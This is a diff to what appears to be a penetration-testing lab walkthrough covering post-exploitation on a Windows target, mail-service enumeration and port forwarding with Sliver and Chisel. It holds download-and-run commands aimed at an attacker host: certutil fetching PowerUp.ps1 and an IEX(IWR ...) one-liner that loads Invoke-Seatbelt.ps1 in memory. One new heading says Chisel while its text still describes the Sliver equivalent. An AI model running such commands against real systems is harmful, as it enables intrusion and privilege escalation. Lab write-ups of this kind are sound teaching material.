@@ -350,8 +350,11 @@ bash
 certutil -urlcache -split -f "http://10.10.15.231:8000/PowerUp.ps1" PowerUp.ps1
 ```
 
+### MailService discovery through CLI
 
-### MailService discovery through the Sliver CLI
+~~~
+Get-CimInstance Win32_Service | Where-Object {$_.ProcessId -eq 1876} | Select-Object Name,DisplayName,State,StartMode,PathName,ProcessId
+~~~
 
 Enumerated the target's listening sockets from the selected callback:
 
@@ -404,7 +407,12 @@ The `tasklist` command is a follow-up verification step; its output has not been
 
 **Binding matters:** `0.0.0.0:17017` and `[::]:17017` mean all IPv4/IPv6 interfaces, not loopback-only. The other listed mail-service ports bind specifically to `127.0.0.1`. A local listener does not prove external reachability: firewall rules can still block connections. The supplied evidence does not establish why 17017 was absent from the earlier scan.
 
-### Forward the service to Kali with Sliver
+### Seatbelt memory only:
+~~~
+IEX(IWR -UseBasicParsing http://10.10.15.231:8888/Invoke-Seatbelt.ps1); Invoke-Seatbelt -Command "-group=system"
+~~~
+
+### Forward the service to Kali with Chisel
 
 Use this as the Sliver equivalent of the described Chisel forward, from a live selected session (`portfwd add --bind 127.0.0.1:17017 --remote 127.0.0.1:17017`).
 
